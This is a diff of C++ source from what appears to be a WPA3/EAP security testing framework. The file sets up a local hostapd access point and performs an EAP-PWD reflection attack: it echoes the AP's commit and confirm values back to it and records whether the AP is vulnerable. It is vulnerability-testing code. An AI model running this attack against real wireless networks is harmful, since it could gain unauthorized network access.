@@ -1,6 +1,5 @@
 #include <nlohmann/json.hpp>
 #include <tins/hw_address.h>
-
 #include "attacks/enterprise/eap_defs.h"
 #include "attacks/enterprise/eap_helper.h"
 #include "attacks/mc_mitm/MonitorSocket.h"
@@ -10,25 +9,20 @@
 #include "setup/program.h"
 #include "system/ip.h"
 #include "system/utils.h"
-
 using namespace std;
 using namespace chrono;
 using namespace filesystem;
 using namespace Tins;
 using namespace wpa3_tester::eap;
 using namespace wpa3_tester::eap_helper;
-
 namespace wpa3_tester::reflection {
 bool run_reflection_exchange(EAP_Att &eap_att) {
 	if(!do_auth(eap_att)) return false;
 	if(!do_assoc(eap_att)) return false;
-
 	// poll for an EAPOL frame satisfying pred, or EAP-Success (returned as empty vector).
 	// returns nullopt on timeout or interrupt.
-
 	if(send_eap_normal_EAP(eap_att)) return false;
 	if(send_eap_normal_EAP_pwd_ID(eap_att)) return false;
-
 	// COMMIT
 	{
 		optional<EapPwdFrame> frame;
@@ -39,7 +33,6 @@ bool run_reflection_exchange(EAP_Att &eap_att) {
 		log(LogLevel::INFO, "EAP-PWD-Commit Request - reflecting scalar+element");
 		send_eapol(eap_att, reflect_commit(*frame));
 	}
-
 	// CONFIRM
 	{
 		optional<EapPwdFrame> frame;
@@ -50,13 +43,10 @@ bool run_reflection_exchange(EAP_Att &eap_att) {
 		log(LogLevel::INFO, "EAP-PWD-Confirm Request - reflecting confirm value");
 		send_eapol(eap_att, reflect_confirm(*frame));
 	}
-
 	return eap_pwd_wait_for_success(eap_att);
 }
-
 void setup_attack(RunStatus &rs) {
 	copy_f(rs.config_path().parent_path() / "config" / "hostapd.eap_user", rs.run_folder() / "hostapd.eap_user");
-
 	program::start(rs, "ap");
 	if(rs.get_actor("ap").get(SK::source) == "internal") {
 		rs.process_manager.wait_for("ap", "AP-ENABLED", seconds(40));
@@ -64,23 +54,19 @@ void setup_attack(RunStatus &rs) {
 	log(LogLevel::INFO, "ap running");
 	ip::set_ip(rs, "ap");
 }
-
 void run_attack(RunStatus &rs) {
 	rs.start_observers();
 	const auto &att_cfg = rs.config().at("attack_config");
 	const auto attacker = rs.get_actor("attacker");
 	const auto ap_actor = rs.get_actor("ap");
-
-	const string identity = att_cfg.at("identity").get<string>();
+	const string identity = att_cfg.at("identity");
 	const string ssid = ap_actor->get(SK::ssid);
-
 	MonitorSocket sock(attacker.get(SK::iface), attacker.get(SK::netns)); // attacker need to be in netns
 	EAP_Att eap_att{
 		sock, ap_actor->get_channel(), attacker.get(SK::mac), ap_actor.get(SK::mac), ssid, identity, 30s
 	};
 	interruptible_sleep(seconds(3)); //FIXME needed for tshark setup?
 	const bool vulnerable = run_reflection_exchange(eap_att);
-
 	rs.save_result({ { "connected", vulnerable } });
 	log(LogLevel::INFO, "Reflection attack result: {}", vulnerable ? "VULNERABLE" : "not vulnerable");
 }
